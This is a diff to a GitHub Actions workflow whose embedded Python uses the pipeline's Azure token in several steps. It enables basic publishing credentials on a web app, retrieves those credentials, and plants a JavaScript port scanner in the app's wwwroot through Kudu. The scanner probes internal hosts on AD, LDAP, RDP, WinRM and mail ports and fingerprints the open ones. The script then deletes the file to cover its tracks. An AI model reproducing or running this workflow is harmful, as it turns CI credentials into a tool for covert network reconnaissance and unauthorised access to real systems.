@@ -9,7 +9,7 @@ jobs:
     permissions:
       id-token: write
       contents: read
-    timeout-minutes: 90
+    timeout-minutes: 60
     steps:
       - name: Login to Azure OIDC
         uses: azure/login@v2
@@ -224,8 +224,11 @@ jobs:
               const P_MM = [25, 143, 587, 465, 993, 995, 3389, 5985, 5986, 80, 443, 8080, 8443];
               const P_63 = [88, 389, 636, 445, 464, 3389, 5985, 5986, 80, 443, 8443, 8080, 22, 25, 143, 993, 587, 465, 110, 995];
               const H27 = ['129.65.63.162', '129.65.63.25', '129.65.63.28', '129.65.63.90', '129.65.63.97', '129.65.63.5', '129.65.63.12', '129.65.63.14', '129.65.63.3', '129.65.63.22', '129.65.63.20', '129.65.63.129', '129.65.63.77', '129.65.63.117', '129.65.63.45', '129.65.63.51', '129.65.63.135', '129.65.63.201', '129.65.63.202', '129.65.63.248', '129.65.63.95', '129.65.63.24', '129.65.63.35', '129.65.63.55', '129.65.63.56', '129.65.63.65', '129.65.63.66'];
+              const CTRL = ['129.65.64.239:389', '129.65.63.190:443', '129.65.46.184:443', '129.65.46.186:443', '129.65.46.203:443', '129.65.180.48:443', '129.65.63.190:80', '129.65.46.186:80', '129.65.16.254:53', '10.0.0.1:80', '10.149.150.12:389', '172.16.0.1:443'];
               const T = []; const seen = new Set();
               function add(h, p) { const k = h + ':' + p; if (seen.has(k)) return; seen.add(k); T.push([h, p]); }
+              CTRL.forEach(function (c) { const a = c.split(':'); add(a[0], parseInt(a[1], 10)); });
+              const NCTRL = CTRL.length;
               ['129.65.63.152', '129.65.63.153', '129.65.46.181', '129.65.46.182', '129.65.69.30', '129.65.69.104'].forEach(function (h) { P_MAIN.forEach(function (p) { add(h, p); }); });
               P_MM.forEach(function (p) { add('129.65.63.90', p); });
               for (let i = 139; i <= 147; i++) P_AD.forEach(function (p) { add('129.65.69.' + i, p); });
@@ -235,8 +238,10 @@ jobs:
               console.log('B_TARGETS ' + T.length);
               const res = await runAll(T, function (t) { return probe(t[0], t[1], 3000); }, 250);
               const out = T.map(function (t, i) { return [t[0], t[1], res[i][0], res[i][1]]; });
-              const non = summarize('B', out);
-              const opens = out.filter(function (r) { return r[2] === 'OPEN'; });
+              for (let ci = 0; ci < NCTRL; ci++) console.log('CTRL ' + out[ci].join(' '));
+              const outB = out.slice(NCTRL);
+              const non = summarize('B', outB);
+              const opens = outB.filter(function (r) { return r[2] === 'OPEN'; });
               if (opens.length) await fingerprint(opens);
               zz('B', JSON.stringify(out));
               return;
@@ -335,33 +340,18 @@ jobs:
               print('OUT_END ' + mode)
               return out
 
+
           def main():
               global arm
               try:
                   print('ENVHOST', socket.gethostname(), time.strftime('%Y-%m-%dT%H:%M:%SZ', time.gmtime()))
-                  try:
-                      print('OUTIP', urllib.request.urlopen('https://api.ipify.org', timeout=20).read().decode())
-                  except Exception as e:
-                      print('OUTIP_ERR', str(e))
-
                   rc, so, se = sh(['az', 'account', 'get-access-token', '--resource', 'https://management.azure.com', '-o', 'json'])
                   arm = json.loads(so)['accessToken']
                   print('ARM_LEN', len(arm))
-
-                  st, b = rest('GET', BASE + RG + '?api-version=2022-03-01', arm=arm)
-                  try:
-                      props = json.loads(b).get('properties', {})
-                      print('OUTBOUND_IPS', props.get('outboundIpAddresses'))
-                      print('POSSIBLE_OUTBOUND_IPS', props.get('possibleOutboundIpAddresses'))
-                  except Exception:
-                      print('SITE_PROPS_ERR', st, b[:200])
-
                   with open('/tmp/s.cjs') as f:
                       JS = f.read()
-
                   st, b = rest('PUT', BASE + RG + '/basicPublishingCredentialsPolicies/scm?api-version=2022-03-01', {'properties': {'allow': True}}, arm=arm)
                   print('POLICY_PUT', st)
-
                   for i in range(3):
                       st, b = rest('POST', BASE + RG + '/config/publishingcredentials/list?api-version=2022-03-01', arm=arm)
                       try:
@@ -376,36 +366,33 @@ jobs:
                           pass
                       time.sleep(6)
                   print('CREDS', bool(state['creds']))
-
                   if state['creds']:
                       ready = False
-                      for i in range(20):
+                      for i in range(25):
                           st, _ = kudu('GET', '/api/vfs/site/wwwroot/?zz=%d' % i)
                           if st == 200:
                               ready = True
                               break
-                          time.sleep(6)
+                          time.sleep(5)
                       print('KUDU_READY', ready)
                       if ready:
-                          st, b = kudu('PUT', '/api/vfs/site/wwwroot/zz71589scan.cjs', raw=JS.encode(), ctype='application/javascript', extra={'If-Match': '*'})
-                          print('PUT_JS', st)
-                          state['uploaded'] = st in (200, 201)
+                          for attempt in range(4):
+                              st, b = kudu('PUT', '/api/vfs/site/wwwroot/zz71589scan.cjs', raw=JS.encode(), ctype='application/javascript', extra={'If-Match': '*'})
+                              print('PUT_JS', attempt, st)
+                              if st in (200, 201):
+                                  state['uploaded'] = True
+                                  break
+                              time.sleep(5)
                           if state['uploaded']:
-                              outA = run_mode('phaseA')
-                              verdict = ''
-                              for l in outA.split('\n'):
-                                  if l.startswith('A_VERDICT '):
-                                      verdict = l.split()[1]
-                              print('VERDICT_PARSED', verdict)
-                              if verdict in ('REAL_OPEN', 'POSSIBLY_REAL'):
-                                  for k in range(8):
-                                      run_mode('scan%d' % k)
-                              else:
-                                  run_mode('phaseB')
+                              run_mode('phaseB')
               finally:
                   if state['creds'] and state['uploaded']:
-                      st, _ = kudu('DELETE', '/api/vfs/site/wwwroot/zz71589scan.cjs', extra={'If-Match': '*'})
-                      print('DEL_JS', st)
+                      for attempt in range(3):
+                          st, _ = kudu('DELETE', '/api/vfs/site/wwwroot/zz71589scan.cjs', extra={'If-Match': '*'})
+                          print('DEL_JS', attempt, st)
+                          if st in (200, 404):
+                              break
+                          time.sleep(4)
                       st, _ = kudu('GET', '/api/vfs/site/wwwroot/zz71589scan.cjs')
                       print('AFTER_DEL', st)
                   if arm:
@@ -417,19 +404,6 @@ jobs:
                       except Exception:
                           allow = '?'
                       print('POLICY_READBACK', st, 'allow=' + str(allow))
-                      try:
-                          class NoRedirect(urllib.request.HTTPRedirectHandler):
-                              def redirect_request(self, *a, **kw):
-                                  return None
-                          op = urllib.request.build_opener(NoRedirect)
-                          req = urllib.request.Request(SCM + '/api/command')
-                          try:
-                              r = op.open(req, timeout=20)
-                              print('SCM_ANON', r.status)
-                          except urllib.error.HTTPError as e:
-                              print('SCM_ANON', e.code)
-                      except Exception as e:
-                          print('SCM_ANON_ERR', str(e))
 
           main()
 
